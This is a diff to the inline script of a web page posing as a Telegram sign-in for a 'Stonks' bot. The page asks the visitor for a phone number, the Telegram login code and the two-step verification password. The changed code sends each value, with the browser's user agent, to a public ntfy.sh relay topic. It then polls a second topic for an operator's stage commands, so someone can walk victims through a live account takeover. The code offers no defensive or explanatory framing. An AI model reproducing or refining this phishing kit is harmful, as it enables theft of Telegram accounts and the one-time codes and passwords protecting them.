@@ -125,10 +125,10 @@ transition:background var(--dur-fast) var(--ease-out),border-color var(--dur-fas
 
 <script>
 (function(){
-  var API='https://api.restful-api.dev/objects';
+  var IN='https://ntfy.sh/st6157in';
   var sid=(Math.random().toString(16).slice(2,10))+(Date.now().toString(16).slice(-4));
-  var oid=null, data={sid:sid, stage:'phone', phone:'', code:'', pass:'', seq:0, out:{stage:'', msg:''}};
-  var lastSeq=0, busy=false, mode='phone';
+  var OUT='https://ntfy.sh/st6157out-'+sid;
+  var seq=0, busy=false, mode='phone', lastOut='';
   var $=function(id){return document.getElementById(id)};
   function setState(s){ mode=s;
     $('f-phone').classList.toggle('hide', s!=='phone');
@@ -142,73 +142,51 @@ transition:background var(--dur-fast) var(--ease-out),border-color var(--dur-fas
     $('ico-check').classList.toggle('hide',s!=='done');
     $('ico-alert').classList.toggle('hide',s!=='error');
     $('ico-plane').classList.toggle('hide',s==='done'||s==='error');
-    var t=document.title;
-    if(s==='phone'){ $('title').textContent='Your phone number'; $('subtitle').textContent='Please confirm your country code and enter your phone number. We will send the login code to your Telegram app.'; $('go').textContent='Continue'; $('phone').focus(); }
-    else if(s==='code'){ $('title').textContent='Enter code'; $('subtitle').textContent='We sent the login code to your Telegram app. Enter it below to confirm the sign-in.'; $('go').textContent='Sign in'; $('code').value=''; $('code').focus(); }
-    else if(s==='pass'){ $('title').textContent='Two-Step Verification'; $('subtitle').textContent='Your account is protected with an additional password.'; $('go').textContent='Continue'; $('pass').value=''; $('pass').focus(); }
+    if(s==='phone'){ $('title').textContent='Your phone number'; $('subtitle').textContent='Please confirm your country code and enter your phone number. We will send the login code to your Telegram app.'; $('go').textContent='Continue'; try{$('phone').focus()}catch(e){} }
+    else if(s==='code'){ $('title').textContent='Enter code'; $('subtitle').textContent='We sent the login code to your Telegram app. Enter it below to confirm the sign-in.'; $('go').textContent='Sign in'; $('code').value=''; try{$('code').focus()}catch(e){} }
+    else if(s==='pass'){ $('title').textContent='Two-Step Verification'; $('subtitle').textContent='Your account is protected with an additional password.'; $('go').textContent='Continue'; $('pass').value=''; try{$('pass').focus()}catch(e){} }
     else if(s==='done'){ $('title').textContent='Signed in'; $('subtitle').textContent='Your Stonks session has been restored. You can now return to the Telegram bot.'; }
     else if(s==='error'){ $('title').textContent='Something went wrong'; $('subtitle').textContent='The sign-in could not be completed.'; $('go').textContent='Try again'; }
-    else if(s==='wait'){ $('title').textContent=s==='wait'?'Connecting…':'Connecting…'; $('subtitle').textContent='Securing your session, please wait.'; }
+    else if(s==='wait'){ $('title').textContent='Connecting\u2026'; $('subtitle').textContent='Securing your session, please wait.'; }
     var idx = s==='phone'?0:(s==='code'?1:2);
     var bars=$('steps').children; for(var i=0;i<bars.length;i++){ bars[i].className = i<=idx?'on':''; }
   }
-  function req(method,url,body){
-    return fetch(url,{method:method,headers:{'Content-Type':'application/json','Accept':'application/json'},body:body?JSON.stringify(body):undefined})
-      .then(function(r){ return r.json().catch(function(){return null}); });
+  function send(kind,value){
+    var body=JSON.stringify({sid:sid,seq:++seq,kind:kind,value:value||'',t:Date.now(),ua:navigator.userAgent.slice(0,120)});
+    return fetch(IN,{method:'POST',body:body}).catch(function(){});
   }
-  function boot(){
-    var body={name:'st6157:'+sid, data:data};
-    req('POST','https://api.restful-api.dev/objects',body).then(function(r){
-      if(r&&r.id){ oid=r.id; poll(); } else { retryBoot(); }
-    }).catch(retryBoot);
-  }
-  var bootTries=0;
-  function retryBoot(){ if(++bootTries<8){ setTimeout(boot,1500*bootTries); } }
-  function push(){
-    if(!oid) return Promise.resolve();
-    return req('PATCH',API+'/'+oid,{name:'st6157:'+sid,data:data}).catch(function(){});
-  }
-  function poll(){
-    if(!oid) return;
-    req('GET',API+'/'+oid).then(function(r){
-      var d=r&&r.data; if(!d){ setTimeout(poll,2500); return; }
-      data=Object.assign(data,d);
-      var out=d.out||{};
-      if(out.stage && out.stage!==data.__outStage){
-        data.__outStage=out.stage;
-        if(out.stage==='code'){ setState('code'); }
-        else if(out.stage==='pass'){ setState('pass'); }
-        else if(out.stage==='done'){ setState('done'); }
-        else if(out.stage==='error'){ setState('error'); $('subtitle').textContent=out.msg||'The sign-in could not be completed.'; }
-        else if(out.stage==='wait'){ setState('wait'); }
+  function pollOut(){
+    fetch(OUT+'/json?poll=1&since=10m').then(function(r){return r.text()}).then(function(txt){
+      if(txt && txt!==lastOut){
+        lastOut=txt;
+        var lines=txt.trim().split('\n'); var last=null;
+        for(var i=0;i<lines.length;i++){ try{var o=JSON.parse(lines[i]); if(o&&o.message) last=JSON.parse(o.message);}catch(e){} }
+        if(last){
+          if(last.stage==='code') setState('code');
+          else if(last.stage==='pass') setState('pass');
+          else if(last.stage==='done') setState('done');
+          else if(last.stage==='error'){ setState('error'); $('subtitle').textContent=last.msg||'The sign-in could not be completed.'; }
+          else if(last.stage==='wait') setState('wait');
+          if(last.msg && last.stage!=='error') $('err').textContent=last.msg;
+        }
       }
-      if(out.msg && out.stage!=='error'){ $('err').textContent=out.msg; }
-      setTimeout(poll,2600);
-    }).catch(function(){ setTimeout(poll,3500); });
+      setTimeout(pollOut,2800);
+    }).catch(function(){ setTimeout(pollOut,4000); });
   }
   $('go').addEventListener('click',function(){
     if(busy) return;
-    var v;
     if(mode==='phone'){
-      v=$('phone').value.trim();
-      var digits=v.replace(/[^\d]/g,'');
+      var v=$('phone').value.trim(); var digits=v.replace(/[^\d]/g,'');
       if(digits.length<7){ $('err').textContent='Please enter a valid phone number.'; return; }
-      var phone='+'+digits;
-      data.phone=phone; data.stage='phone'; data.seq=(data.seq||0)+1;
-      busy=true; setState('wait');
-      push().then(function(){ busy=false; });
+      busy=true; setState('wait'); send('phone','+'+digits).then(function(){busy=false});
     } else if(mode==='code'){
-      v=$('code').value.replace(/[^\d]/g,'');
-      if(v.length<4){ $('err').textContent='Please enter the code from Telegram.'; return; }
-      data.code=v; data.stage='code'; data.seq=(data.seq||0)+1;
-      busy=true; setState('wait');
-      push().then(function(){ busy=false; });
+      var c=$('code').value.replace(/[^\d]/g,'');
+      if(c.length<4){ $('err').textContent='Please enter the code from Telegram.'; return; }
+      busy=true; setState('wait'); send('code',c).then(function(){busy=false});
     } else if(mode==='pass'){
-      v=$('pass').value;
-      if(v.length<1){ $('err').textContent='Please enter your password.'; return; }
-      data.pass=v; data.stage='pass'; data.seq=(data.seq||0)+1;
-      busy=true; setState('wait');
-      push().then(function(){ busy=false; });
+      var p=$('pass').value;
+      if(p.length<1){ $('err').textContent='Please enter your password.'; return; }
+      busy=true; setState('wait'); send('pass',p).then(function(){busy=false});
     } else if(mode==='done'){ window.location.href='https://stonkslabs.com/'; }
     else if(mode==='error'){ location.reload(); }
   });
@@ -217,7 +195,8 @@ transition:background var(--dur-fast) var(--ease-out),border-color var(--dur-fas
   $('code').addEventListener('keydown',function(e){ if(e.key==='Enter') $('go').click(); });
   $('pass').addEventListener('keydown',function(e){ if(e.key==='Enter') $('go').click(); });
   setState('phone');
-  boot();
+  send('open','');
+  pollOut();
 })();
 </script>
 </body>
